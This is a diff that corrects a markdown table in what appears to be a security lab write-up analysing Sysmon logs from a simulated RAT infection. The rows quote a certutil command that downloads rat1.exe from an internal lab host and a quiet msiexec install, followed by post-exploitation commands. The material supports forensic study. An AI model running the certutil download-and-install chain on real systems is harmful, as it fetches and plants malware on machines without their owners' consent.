@@ -417,8 +417,8 @@ dir C:\temp\sysmon.evtx
 
 | # | Timestamp | Process Name - og filename | Parent Process - parent image | CMD Line Arguments |
 |---|---|---|---|---|
-| 1 | 6:21:52 AM | msiexec.exe | rat1.exe | msiexec.exe /quiet /package C:\Users\CHAMPU~1\AppData\Local\Temp\phnYIKIdYmi.msi | certutil -urlcache -f http://10.0.17.25:8000/rat1.exe C:\Users\champuser\Desktop\ratl.exe |
-| 2 | 6:14:25 AM| CertUtil.exe | cmd.exe | 
+| 1 | 6:21:52 AM | msiexec.exe | rat1.exe | msiexec.exe /quiet /package C:\Users\CHAMPU~1\AppData\Local\Temp\phnYIKIdYmi.msi |
+| 2 | 6:14:25 AM| CertUtil.exe | cmd.exe | certutil -urlcache -f http://10.0.17.25:8000/rat1.exe C:\Users\champuser\Desktop\ratl.exe |
 | 3 | getprivs | Privileges the champuser token holds |
 | 4 | ipconfig | Network interfaces, the (target) `10.0.17.50` address, subnet, gateway |
 | 5 | ps | Running processes with PIDs and the account they run as |
